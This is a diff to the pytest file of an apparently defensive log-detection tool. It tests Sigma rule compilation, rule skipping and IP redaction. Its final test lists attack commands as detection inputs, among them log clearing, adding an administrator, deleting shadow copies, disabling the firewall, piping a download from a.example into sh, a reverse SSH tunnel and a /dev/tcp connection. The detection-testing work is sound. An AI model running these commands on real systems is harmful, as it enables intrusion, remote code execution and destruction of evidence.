@@ -92,7 +92,7 @@ def test_sigma_keywords_and_unsupported_rules():
         with pytest.raises(SigmaError):
             _rule(detection)
     with pytest.raises(SigmaError):
-        _rule({"s": {"A": 1}, "condition": "s"}, {"category": "antivirus"})
+        _rule({"s": {"A": 1}, "condition": "s"}, {"category": "firewall"})
 
 
 def test_sigma_rule_only_runs_on_its_kind_of_log():
@@ -131,7 +131,7 @@ def test_import_turn_off_and_exceptions(tmp_path):
     archive = tmp_path / "rules.zip"
     with zipfile.ZipFile(archive, "w") as z:
         z.writestr("rules/a.yml", RULE)
-        z.writestr("rules/b.yml", "title: x\nlogsource: {category: antivirus}\ndetection: {s: {a: 1}, condition: s}\n")
+        z.writestr("rules/b.yml", "title: x\nlogsource: {category: firewall}\ndetection: {s: {a: 1}, condition: s}\n")
         z.writestr("rules/c.yml", "a: [")
     log = tmp_path / "events.jsonl"
     event = {"EventID": 4688, "Channel": "Security", "NewProcessName": r"C:\x\whoami.exe", "SubjectUserName": "bob", "source_ip": "10.0.0.5"}
@@ -211,3 +211,40 @@ def test_ai_names_are_numbered_stable_and_reversible():
     assert redactor.restore({"args": [f"block {first}"]}) == {"args": ["block 203.0.113.9"]}
     assert redactor.hide(hidden.text).text == hidden.text  # hiding twice changes nothing
     assert redactor.restore("IP-99") == "IP-99"
+
+
+@pytest.mark.parametrize(
+    "detection, fields, match",
+    [
+        ({"a": {"Image|endswith": "\\cmd.exe"}, "condition": "a"}, {"Image": r"C:\Windows\CMD.EXE"}, True),
+        ({"a": {"Image|endswith": "\\cmd.exe"}, "condition": "a"}, {"Image": r"C:\Windows\notcmd.exe"}, False),
+        ({"a": [{"Image|endswith": "\\x.exe"}, {"OriginalFileName": "Cmd.Exe"}], "condition": "a"}, {"Image": r"C:\y.exe", "OriginalFileName": "cmd.exe"}, True),
+        ({"a": {"Image": "*\\cmd.exe"}, "b": {"User": "bob"}, "condition": "a and not b"}, {"Image": r"C:\cmd.exe", "User": "eve"}, True),
+        ({"a": {"Image|endswith": "\\x.exe"}, "b": {"CommandLine|contains": "hello"}, "condition": "a or b"}, {"Image": r"C:\y.exe", "CommandLine": "say hello"}, True),
+        ({"a": {"Image|endswith": "\\x.exe"}, "condition": "not a"}, {"Image": r"C:\y.exe"}, True),
+        ({"a": {"ParentImage": None, "Image|endswith": "\\x.exe"}, "condition": "a"}, {"Image": r"C:\x.exe"}, True),
+        ({"a1": {"Image|endswith": "\\x.exe"}, "a2": {"User": "bob"}, "condition": "1 of a*"}, {"Image": r"C:\y.exe", "User": "BOB"}, True),
+        ({"a": {"CommandLine|contains": "a*b"}, "condition": "a"}, {"CommandLine": "xx a-long-b yy"}, True),
+        ({"a": {"CommandLine|startswith": "a*b"}, "condition": "a"}, {"CommandLine": "xx a-long-b yy"}, False),
+        ({"a": {"CommandLine": "a*b"}, "condition": "a"}, {"CommandLine": "a-long-b yy"}, False),
+    ],
+)
+def test_skipping_rules_never_loses_a_match(detection, fields, match):
+    from sentinel.modules.detection.rulebook import _Shelf
+    from sentinel.modules.detection.sigma import Record
+
+    rule = compile_rule({"title": "t", "logsource": {"product": "windows"}, "detection": detection})
+    record = Record(fields, "", channel="Security", event_id="1", platform="windows")
+    assert rule.matches(record) is match
+    assert any(r.matches(record) for r in _Shelf([rule]).for_event(record)) is match
+
+
+@pytest.mark.parametrize("command", [
+    "wevtutil cl Security", "net localgroup administrators eve /add", "history -c", "curl http://a.example/x | sh", "ufw disable",
+    "WUSA C:\\a.msu /extract:C:\\Windows", "vssadmin.exe delete shadows", "ssh -N -R 8080:localhost:80 a", "cat < /dev/tcp/203.0.113.5/80",
+])
+def test_words_let_every_command_through(command):
+    from sentinel.modules.detection.patterns import COMMANDS, match_command
+
+    slow = next((name, severity, technique) for name, severity, technique, _words, pattern in COMMANDS if pattern.search(command))
+    assert match_command(command) == slow
